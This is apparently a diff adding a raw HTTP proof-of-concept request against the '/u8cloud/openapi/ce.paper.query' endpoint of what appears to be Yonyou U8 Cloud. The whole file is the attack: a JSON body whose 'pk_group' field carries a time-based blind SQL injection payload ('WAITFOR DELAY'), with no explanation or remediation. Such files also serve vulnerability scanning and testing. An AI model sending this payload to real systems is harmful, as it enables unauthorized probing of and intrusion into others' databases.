@@ -1,0 +1,16 @@
+POST /u8cloud/openapi/ce.paper.query?appcode=lbsj&isEncrypt=N&trantype=paperexecute HTTP/1.1
+Host: 
+Content-Type: application/json
+Content-Length: 141
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/58.0.3029.110 Safari/537.3
+Connection: close
+Accept-Encoding: gzip
+
+{
+    "paperexecute": [
+        {
+            "pk_group": "1'; WAITFOR DELAY '0:0:4'--",
+            "pk_paper": "1"
+        }
+    ]
+}
